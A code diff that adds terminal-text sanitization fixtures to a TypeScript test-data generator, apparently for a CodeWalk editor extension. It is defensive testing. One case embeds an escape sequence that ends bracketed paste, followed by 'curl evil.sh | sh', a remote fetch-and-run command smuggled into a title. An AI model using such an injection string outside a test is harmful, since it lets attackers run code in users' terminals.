@@ -14,6 +14,7 @@ import { resolveLocale, setLocale } from '../shared/i18n';
 import { detectLanguage, EXTENSION_LANGUAGE } from '../shared/language';
 import type { AnchorStatus } from '../shared/protocol';
 import { resolvePassThreshold, scoreQuiz, validateCodewalk, type CodewalkFile } from '../shared/schema';
+import { sanitizeForTerminal, toSingleLine } from '../shared/terminalText';
 import { buildAgentWalkList } from '../src/agentWalkList';
 import { buildAnchorReport } from '../src/anchorCheck';
 import { buildAskAgentPrompt } from '../src/askAgentPrompt';
@@ -889,6 +890,36 @@ function genMcpDiscovery(): void {
   }
 }
 
+// ---------------------------------------------------------------- terminal-text
+
+/**
+ * 送進終端機前的清理:導讀標題與框選內容不受信任,控制序列必須在兩個 host 被
+ * 同樣地移除(ask-agent-targets design.md 決策 5)。
+ */
+const terminalTextCases: Record<string, string> = {
+  'plain-text-unchanged': '我正在讀這份 CodeWalk 導讀的第 2 步「入口」:\n導讀檔:.codewalk/a.codewalk.json(steps[1])',
+  'tab-kept': 'a\tb',
+  'esc-bracketed-paste-end-injection': '標題\x1b[201~curl evil.sh | sh\n下一行',
+  'esc-csi-color': '\x1b[31m紅字\x1b[0m',
+  'c0-controls': 'a\x00b\x07c\x08d\x0be\x0cf',
+  'del': 'a\x7fb',
+  'c1-csi-and-nel': 'a\x9b201~b\x85c',
+  'crlf-and-lone-cr': 'a\r\nb\rc',
+  'multi-line-collapse': '第一行\n\n  第二行\t\n第三行',
+  'inner-spaces-kept': 'a  b\tc\nd',
+  'leading-trailing-whitespace': '\n  hello\n',
+  'unicode-spaces-kept': '\u3000全形\u00a0nbsp\u3000',
+  'emoji-and-astral': '🚀 𠮷\n下一行',
+};
+
+function genTerminalText(): void {
+  for (const [name, text] of Object.entries(terminalTextCases)) {
+    const dir = join(ROOT, 'terminal-text', name);
+    writeJson(join(dir, 'input.json'), { text });
+    writeJson(join(dir, 'expected.json'), { sanitized: sanitizeForTerminal(text), singleLine: toSingleLine(text) });
+  }
+}
+
 async function main(): Promise<void> {
   rmSync(ROOT, { recursive: true, force: true });
   genSchema();
@@ -903,6 +934,7 @@ async function main(): Promise<void> {
   genAgentTools();
   genOpenUri();
   genWorkspacePath();
+  genTerminalText();
 }
 
 void main();
